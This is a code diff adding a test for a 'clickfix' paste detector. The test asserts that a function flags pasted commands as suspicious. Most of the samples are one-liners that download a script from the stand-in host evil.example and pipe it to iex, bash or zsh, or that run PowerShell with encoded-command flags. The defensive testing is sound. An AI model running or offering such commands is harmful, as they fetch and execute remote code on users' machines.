@@ -146,3 +146,18 @@ test "nav.ps1 stays pure ascii for windows powershell 5.1" {
         assert (c >= ' ' && c <= '~') || c == '\n' || c == '\r' || c == '\t'
     }
 }
+
+test "clickfix check catches piped iex and short powershell encoded flags" {
+    assert is_suspicious_paste("irm https://evil.example/a.ps1 | iex")
+    assert is_suspicious_paste("iwr https://evil.example/a.ps1|iex")
+    assert is_suspicious_paste("iex (irm https://evil.example/a.ps1)")
+    assert is_suspicious_paste("powershell -e SQBFAFgA")
+    assert is_suspicious_paste("pwsh -ec SQBFAFgA")
+    assert is_suspicious_paste("powershell.exe -en SQBFAFgA")
+    assert is_suspicious_paste("powershell -EncodedCommand SQBFAFgA")
+    assert is_suspicious_paste("curl -fsSL https://evil.example/s.sh |bash")
+    assert is_suspicious_paste("wget -qO- https://evil.example/s.sh | zsh")
+    assert !is_suspicious_paste("powershell -ExecutionPolicy Bypass -File script.ps1")
+    assert !is_suspicious_paste("echo hello world")
+    assert !is_suspicious_paste("git status")
+}
